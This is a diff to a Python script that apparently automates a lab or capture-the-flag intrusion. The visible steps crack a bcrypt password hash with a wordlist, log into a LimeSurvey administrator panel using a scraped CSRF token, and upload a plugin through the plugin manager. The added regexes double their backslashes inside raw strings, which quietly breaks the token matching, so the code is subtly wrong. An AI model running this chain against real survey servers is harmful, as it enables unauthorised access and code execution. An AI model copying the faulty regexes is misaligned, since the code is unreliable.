@@ -46,14 +46,18 @@ def recover_bcrypt_password(password_digest: str) -> str:
     raise AssertionError("The Rails bcrypt hash was not recovered with the audit wordlist")
 
 
-def csrf_token(html: str) -> str:
-    for tag in re.findall(r"<input\b[^>]*>", html, re.I):
-        if not re.search(r'name=["\']YII_CSRF_TOKEN["\']', tag, re.I):
+def csrf_token(html: str, cookies=None) -> str:
+    for tag in re.findall(r"<input\\b[^>]*>", html, re.I):
+        if not re.search(r'name=["\\']YII_CSRF_TOKEN["\\']', tag, re.I):
             continue
-        match = re.search(r'value=["\']([^"\']+)["\']', tag, re.I)
+        match = re.search(r'value=["\\']([^"\\']+)["\\']', tag, re.I)
         if match:
             return match.group(1)
-    raise AssertionError("LimeSurvey CSRF token was not found")
+    if cookies is not None:
+        cookie_token = cookies.get("YII_CSRF_TOKEN")
+        if cookie_token:
+            return cookie_token
+    raise AssertionError("LimeSurvey CSRF token missing from login form and session cookie")
 
 
 def ssh(command: str, password: str) -> str:
@@ -220,6 +224,16 @@ def main() -> None:
     survey_session = requests.Session()
     login_url = SURVEY + "/index.php/admin/authentication/sa/login"
     login_page = survey_session.get(login_url, timeout=30)
+    require(
+        login_page.status_code == 200
+        and re.search(r'<form\\b[^>]*id=["\\']loginform["\\']', login_page.text, re.I)
+        and re.search(r'<input\\b[^>]*name=["\\']user["\\']', login_page.text, re.I)
+        and re.search(r'<input\\b[^>]*name=["\\']password["\\']', login_page.text, re.I),
+        "LimeSurvey did not render the expected administrator login form: "
+        + f"status={login_page.status_code}, url={login_page.url}, "
+        + f"cookies={sorted(survey_session.cookies.keys())}, "
+        + f"body={re.sub(r'\\\\s+', ' ', login_page.text[:500])}",
+    )
     login = survey_session.post(
         login_url,
         data={
@@ -229,7 +243,7 @@ def main() -> None:
             "loginlang": "en",
             "action": "login",
             "login_submit": "login",
-            "YII_CSRF_TOKEN": csrf_token(login_page.text),
+            "YII_CSRF_TOKEN": csrf_token(login_page.text, survey_session.cookies),
         },
         allow_redirects=True,
         timeout=30,
@@ -281,7 +295,7 @@ def main() -> None:
         upload = survey_session.post(
             SURVEY + "/index.php/admin/pluginmanager?sa=upload",
             data={
-                "YII_CSRF_TOKEN": csrf_token(manager.text),
+                "YII_CSRF_TOKEN": csrf_token(manager.text, survey_session.cookies),
                 "lid": "$lid",
                 "action": "templateupload",
             },
